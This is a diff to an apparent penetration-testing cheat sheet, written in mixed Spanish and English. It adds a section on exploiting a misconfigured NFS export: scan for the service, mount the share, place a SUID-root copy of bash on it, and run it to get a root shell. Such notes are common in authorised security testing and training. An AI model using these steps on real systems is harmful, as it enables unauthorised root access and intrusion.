@@ -562,7 +562,25 @@ https://www.hackingarticles.in/metasploit-for-pentester-migrate/
 **pkexec CVE-2021-4034**
 
 `make` (And execute)
+
+
+**NFS MISCONFIGURATION**
+
+`nmap -p2049 [IPRANGE]` (Detecta el servicio NFS)
+
+`sudo apt-get install nfs-common`
+
+`showmount -e [IP]` (Check if an resource is available to mount)
+
+`sudo mount -t nfs [IP]:/home /tmp/nfs` (Monta la unidad)
  
+`cp /bin/bash /tmp/nfs`
+
+`sudo chmod +s /tmp/nfs/bash`
+
+`./bash -p`
+
+
 
 **Dump hashes**
 
